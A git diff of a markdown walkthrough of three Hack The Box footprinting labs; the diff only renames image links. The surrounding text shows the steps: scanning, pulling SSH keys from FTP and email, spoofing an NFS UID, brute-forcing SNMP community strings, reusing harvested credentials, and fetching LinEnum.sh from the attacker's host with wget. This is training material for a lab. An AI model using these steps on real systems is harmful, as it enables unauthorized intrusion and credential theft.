@@ -20,7 +20,7 @@ Additionally, our teammates have found the following credentials "`ceil`:`qwer12
 The administrators have stored a `flag.txt` file on this server to track our progress and measure success. Fully enumerate the target and submit the contents of this file as proof.
 ## Overview
 
-![[Footprinting - Easy.png]]
+![[Footprinting - Easy.webp]]
 ## Walkthrough
 
 ### Nmap
@@ -38,7 +38,7 @@ This identified:
 - DNS on 53/tcp
 - Additional FTP Server on 2121/tcp with the banner `220 ProFTPD Server (Ceil's FTP)`
 
-![[Pasted image 20260717152346.png]]
+![[Pasted image 20260717152346.webp]]
 *Output of nmap scan showing open ports and identified banner*
 
 ### SSH 22 Enumeration
@@ -52,7 +52,7 @@ ssh ceil@$RHOST
 
 Getting a `Permission denied (publickey)`, indicating a Public-Key Authentication method is used.
 
-![[Pasted image 20260717153126.png]]
+![[Pasted image 20260717153126.webp]]
 *ssh output denoting Permission denied (publickey)*
 
 Determine which authentication methods are accepted with the `nmap` script `ssh-auth-methods` for the user `ceil` 
@@ -62,7 +62,7 @@ sudo nmap -p22 --script ssh-auth-methods --script-args="ssh.user=ceil" $RHOST
 
 This reveals the only supported authentication is through `publickey`, validating the Public-Key Authentication method.
 
-![[Pasted image 20260717154348.png]]
+![[Pasted image 20260717154348.webp]]
 *nnap ssh-auth-methods script revealing publickey as the only supported authentication method*
 
 ### FTP 2121 Enumeration
@@ -79,7 +79,7 @@ ls -aR
 ```
 
 Find the hidden `.ssh/` directory containing the private key `id_rsa`
-![[Pasted image 20260717170415.png]]
+![[Pasted image 20260717170415.webp]]
 *files listed from ftp server containing ssh private key file*
 
 Download this to local host
@@ -94,7 +94,7 @@ Preview to verify content is intact
 head id_rsa
 ```
 
-![[Pasted image 20260717170726.png]]
+![[Pasted image 20260717170726.webp]]
 *Contents of private key file id_rsa*
 
 ### Connect using SSH private key
@@ -109,7 +109,7 @@ SSH using retrieved private key, providing shell to user `ceil`
 ssh -i id_rsa ceil@$RHOST
 ```
 
-![[Pasted image 20260717171057.png]]
+![[Pasted image 20260717171057.webp]]
 *SSH into user shell*
 
 Search for `flag.txt`
@@ -117,7 +117,7 @@ Search for `flag.txt`
 find / -name "flag.txt" 2>/dev/null
 ```
 
-![[Pasted image 20260717172250.png]]
+![[Pasted image 20260717172250.webp]]
 *Captured flag.txt*
 
 ## Issues & How I Solved Them
@@ -134,7 +134,7 @@ Our customer agreed to this and added this server to our scope. Here, too, the g
 
 ## Overview
 
-![[Footprinting - Medium.png]]
+![[Footprinting - Medium.webp]]
 ## Walkthrough
 
 ### Nmap
@@ -151,7 +151,7 @@ Ports identified:
 - <span style="color:#6666FF">RDP on 3389</span>
 - <span style="color:#FF66FF">WINRM on 5985</span>
 
-![[Pasted image 20260723164513.png]]
+![[Pasted image 20260723164513.webp]]
 *Identified ports from nmap scan*
 
 ### NFS Enumeration
@@ -166,7 +166,7 @@ sudo nmap --script nfs* -sV -p111,2049 $RHOST
 ```
 
 Both these commands reveal an available share `/TechSupport`
-![[Pasted image 20260723174004.png]]
+![[Pasted image 20260723174004.webp]]
 *NFS Enumeration commands revealing an accessible NFS share*
 
 Create local mount point and mount to `/TechSupport` found from `showmount` and `nmap` NSE scans
@@ -180,7 +180,7 @@ List directory contents and permissions for `/target-nfs`. This shows the UID fo
 ls -la
 ```
 
-![[Pasted image 20260723175708.png]]
+![[Pasted image 20260723175708.webp]]
 *Listing directory details show the owner of the directory has a UID of 4294967294*
 
 With this a user can be created with the same UID that can give us permission to access the directory and contents. List directory details to verify permission resolved to local `nfsuser`
@@ -188,7 +188,7 @@ With this a user can be created with the same UID that can give us permission to
 sudo useradd -u 4294967294 -o -M nfsuser
 ls -la
 ```
-![[Pasted image 20260723182040.png]]
+![[Pasted image 20260723182040.webp]]
 *Listing directory details show the owner of the directory as user `nfsuser`*
 
 Access mount as the UID and list out contents of directory
@@ -197,7 +197,7 @@ sudo -u nfsuser find ./target-nfs -ls
 ```
 This identified a file that stood out with a higher file size, indicating file contents. 
 
-![[Pasted image 20260724080538.png]]
+![[Pasted image 20260724080538.webp]]
 *Listed NFS share revealing file of interest*
 
 Read the contents of the file and we find a set of credentials `alex`:`lol123!mD`
@@ -205,7 +205,7 @@ Read the contents of the file and we find a set of credentials `alex`:`lol123!mD
 sudo -u nfsuser cat ./target-nfs/ticket4238791283782.txt
 ```
 
-![[Pasted image 20260724083338.png]]
+![[Pasted image 20260724083338.webp]]
 *Credential found from ticket contents*
 
 ### SMB Enumeration
@@ -228,7 +228,7 @@ Next is to try use the gathered credential from NFS `alex`:`lol123!mD`
 crackmapexec smb $RHOST --shares -u $USER -p $PASS
 ```
 The credentials work and this reveals `devshare` with `READ,WRITE` access.
-![[Pasted image 20260724100916.png]]
+![[Pasted image 20260724100916.webp]]
 *`crackmapexec` enumerating shares accessible by the user `alex`, revealing `devshare`*
 
 Access `devshare` using `smbclient`
@@ -245,7 +245,7 @@ get important.txt
 !cat important.txt; ehco
 ```
 This reveals another set of credentials `sa`:`87N1ns@slls83`. `sa` is typically tied to a System Administrator for MSSQL.
-![[Pasted image 20260724103742.png]]
+![[Pasted image 20260724103742.webp]]
 *Contents of `important.txt` file found from smb share `devshare`*
 
 ### RDP Enumeration
@@ -254,10 +254,10 @@ Exploring the RDP service, a connection can be made using alex's credentials `al
 xfreerdp /u:$USER /p:$PASS /v:$RHOST
 ```
 This leads to a windows desktop and shortcut to `Microsoft SQL Server Manamgent Studio 18`.
-![[Pasted image 20260726215938.png]]
+![[Pasted image 20260726215938.webp]]
 *Remote desktop on a windows machine with shortcut to MSSQL Server Management*
 Run this as administrator using the credential found `sa`:`87N1ns@slls83`. Connect to the server using `Windows Authentication`
-![[Pasted image 20260726220150.png]]
+![[Pasted image 20260726220150.webp]]
 *SQL Server connect with Windows Authentication*
 
 ### MSSQL Enumeration
@@ -293,9 +293,9 @@ SELECT *
 FROM devsacc
 WHERE name = 'HTB';
 ```
-![[Pasted image 20260726221917.png]]
-![[Pasted image 20260726222709.png]]
-![[Pasted image 20260726223251.png]]
+![[Pasted image 20260726221917.webp]]
+![[Pasted image 20260726222709.webp]]
+![[Pasted image 20260726223251.webp]]
 ## Issues & How I Solved Them
 
 **Issue 1:**
@@ -339,7 +339,7 @@ The third server is an MX and management server for the internal network. Subseq
 ## Overview
 
 
-![[Footprinting - Hard.png]]
+![[Footprinting - Hard.webp]]
 ## Walkthrough
 
 ### Nmap
@@ -364,9 +364,9 @@ Nmap scans identified
 - imap on ports 143 and 993
 - SNMP on UDP 161
 
-![[Pasted image 20260731170633.png]]
+![[Pasted image 20260731170633.webp]]
 *nmap TCP scan*
-![[Pasted image 20260731171001.png]]
+![[Pasted image 20260731171001.webp]]
 *nmap UDP scan*
 
 ### SNMP Enumeration
@@ -376,7 +376,7 @@ Perform community string brute forcing with `onesixone`
 onesixtyone -c /usr/share/seclists/Discovery/SNMP/snmp.txt $RHOST
 ```
 This found the community string `backup`
-![[Pasted image 20260731171307.png]]
+![[Pasted image 20260731171307.webp]]
 *brute forcer `onesixone` revealing community string `backup`*
 
 Using this community string we can perform a targeted OID brute force using `braa`
@@ -384,7 +384,7 @@ Using this community string we can perform a targeted OID brute force using `bra
 braa backup@$RHOST:.1.3.6.*
 ```
 This reveals a credential `tom`:`NMds732Js2761`
-![[Pasted image 20260731171728.png]]
+![[Pasted image 20260731171728.webp]]
 *Credential exposed through OID brute forcing*
 
 
@@ -408,7 +408,7 @@ Read raw message header and body
 RETR 1
 ```
 This returns and email with the subject `KEY` with the content an openssh private key
-![[Pasted image 20260731173156.png]]
+![[Pasted image 20260731173156.webp]]
 *Email content with openssh private key*
 Copy the private key into local file `id_rsa`.
 
@@ -419,7 +419,7 @@ sudo nmap -p22 --script ssh-auth-methods --script-args="ssh.user=$USER" $RHOST
 ```
 The only supported auth method being `publickey'
 
-![[Pasted image 20260731173805.png]]
+![[Pasted image 20260731173805.webp]]
 *Nmap scan listing supported authentication of `publickey`*
 
 With the private key, change permissions to meet security requirements
@@ -432,7 +432,7 @@ ssh -i id_rsa $USER@$RHOST
 ```
 This provides us a shell to `tom`'s account
 
-![[Pasted image 20260731174559.png]]
+![[Pasted image 20260731174559.webp]]
 *SSH into `tom`'s account*
 
 ### Linux Enumeration
@@ -446,8 +446,8 @@ wget http://$LHOST:8000/LinEnum.sh
 ```
 
 Running `LinEnum.sh` on `tom`'s shell reveals `MySQL` is used, along with `.bash_history` show usage of `MySQL` logging in with user `tom`
-![[Pasted image 20260731175446.png]]
-![[Pasted image 20260731180100.png]]
+![[Pasted image 20260731175446.webp]]
+![[Pasted image 20260731180100.webp]]
 *LinEnum.sh output revealing usage of `MySQL`*
 
 Logging into `MySQL` with user `tom`, enter the password once the prompt appears `NMds732Js2761`
@@ -457,7 +457,7 @@ mysql -u tom -p
 
 This gives us access to the `MySQL` server
 
-![[Pasted image 20260731180320.png]]
+![[Pasted image 20260731180320.webp]]
 *Connection to `MySQL` Server*
 
 ### Enumerate MySQL
@@ -467,7 +467,7 @@ List databases
 SHOW DATABASES;
 ```
 This lists a database called `users`
-![[Pasted image 20260731180602.png]]
+![[Pasted image 20260731180602.webp]]
 *MySQL list of databases, including `users`*
 
 Select the `users` database
@@ -479,14 +479,14 @@ List tables in the database
 SHOW TABLES;
 ```
 This reveals a table called `users`
-![[Pasted image 20260731180937.png]]
+![[Pasted image 20260731180937.webp]]
 *Tables listed in the database `users`*
 
 Identify column names/types
 ```mysql
 SHOW COLUMNS FROM users;
 ```
-![[Pasted image 20260731181055.png]]
+![[Pasted image 20260731181055.webp]]
 *Listed Columns for Fields in the table and Type*
 
 Target search for the user `HTB`
@@ -494,7 +494,7 @@ Target search for the user `HTB`
 SELECT * FROM users WHERE username='HTB';
 ```
 This reveals the password for the user `HTB`
-![[Pasted image 20260731181622.png]]
+![[Pasted image 20260731181622.webp]]
 *`MySQL` targeted search on the user `HTB` to reveal the password*
 ## Issues & How I Solved Them
 
